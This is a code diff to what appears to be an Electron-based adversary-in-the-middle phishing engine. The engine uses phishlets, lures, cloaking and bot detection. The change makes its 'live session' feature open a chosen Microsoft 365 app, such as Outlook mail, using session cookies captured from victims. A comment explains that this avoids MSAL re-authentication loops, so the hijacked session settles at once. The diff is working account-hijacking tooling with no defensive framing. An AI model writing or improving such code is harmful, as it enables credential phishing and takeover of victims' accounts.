@@ -13,6 +13,7 @@ const { shell } = require('electron');
 const { openDb } = require('./db');
 const { PhishletLoader, loadFile } = require('./phishlets/loader');
 const { ProxyServer, compilePhishlet } = require('./proxy/server');
+const { mapHost } = require('./proxy/rewrite');
 const { Cloak, LureStore } = require('./proxy/cloak');
 const { BotGuard } = require('./proxy/botguard');
 const { sessionWarnings, indicatorsFor } = require('./session-indicators');
@@ -400,12 +401,31 @@ class Engine extends EventEmitter {
     // hit; without it the live browser gets the 404 decoy. One stable lure per
     // phishlet, reused.
     const lure = this.liveLure(session.phishlet);
-    const targetUrl = `https://${primary}${this.httpsPort === 443 ? '' : `:${this.httpsPort}`}/?l=${lure}`;
-    const token = this.live.register({ cookies: latest.cookies, targetUrl, phishHost: primary });
+    const port = this.httpsPort === 443 ? '' : `:${this.httpsPort}`;
+    // Prefer the phishlet's `live_target` (an app URL): the login-host root
+    // drags the whole M365 portal -> m365 -> Copilot chain, whose client MSAL
+    // bootstrap re-auths in a loop, while an app happy with the SSO cookie
+    // settles at once.
+    const target = this.liveTarget(session.phishlet) || { host: primary, path: '/' };
+    const targetUrl = `https://${target.host}${port}${target.path}${target.path.includes('?') ? '&' : '?'}l=${lure}`;
+    const token = this.live.register({ cookies: latest.cookies, targetUrl, phishHost: target.host });
     const url = this.live.url(token);
     this.emit('log', { type: 'open-live', sessionId: id, url, target: targetUrl });
     await this.openExternal(url);
     return { url, target: targetUrl, cookieCount: latest.cookies.length, expiresInMs: this.live.ttlMs };
+  }
+
+  // Resolve a phishlet's `live_target` (an ORIGIN url like
+  // `outlook.office.com/mail/`) to our phish host + path.
+  liveTarget(phishletName) {
+    const compiled = (this.proxy && this.proxy.phishlets || []).find((p) => p.name === phishletName);
+    if (!compiled || !compiled.liveTarget) return null;
+    const slash = compiled.liveTarget.indexOf('/');
+    const origHost = slash === -1 ? compiled.liveTarget : compiled.liveTarget.slice(0, slash);
+    const targetPath = slash === -1 ? '/' : compiled.liveTarget.slice(slash);
+    const host = mapHost(origHost, compiled.hostMap);
+    if (!host) return null;
+    return { host, path: targetPath };
   }
 
   // A reusable lure for live-session targets. `label: 'live'` keeps it out of the
